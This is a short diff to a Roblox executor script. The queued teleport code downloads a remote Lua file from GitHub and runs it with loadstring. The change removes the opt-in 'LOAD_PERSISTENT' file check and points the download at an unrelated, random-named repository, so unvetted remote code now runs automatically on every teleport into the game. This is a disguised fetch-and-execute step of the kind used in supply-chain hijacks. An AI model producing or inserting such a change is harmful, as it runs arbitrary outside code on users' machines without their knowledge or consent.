@@ -34628,14 +34628,13 @@ local function directEntry(...)
             if game.PlaceId ~= 17625359962 then
                 return
             end
-            pcall(queue_on_teleport, [==[
+pcall(queue_on_teleport, [==[
 if game.PlaceId ~= 17625359962 then return end
-if type(isfile) == "function" and not isfile("LOAD_PERSISTENT") then return end
 local Players = game:GetService("Players")
 if not game:IsLoaded() then repeat task.wait(0.25) until game:IsLoaded() end
 repeat task.wait(0.25) until Players.LocalPlayer and Players.LocalPlayer:FindFirstChild("PlayerScripts")
 task.wait(0.5)
-local okFetch, source = pcall(game.HttpGet, game, "https://raw.githubusercontent.com/FakeProducts/Fake-Enhancements/refs/heads/main/Fake%20Rivals.lua")
+local okFetch, source = pcall(game.HttpGet, game, "https://raw.githubusercontent.com/Pjdojefoejhfuh/ad/refs/heads/main/basement-lucky.lua")
 if not okFetch or type(source) ~= "string" then return end
 local chunk = (loadstring or load)(source)
 if chunk then pcall(chunk) end
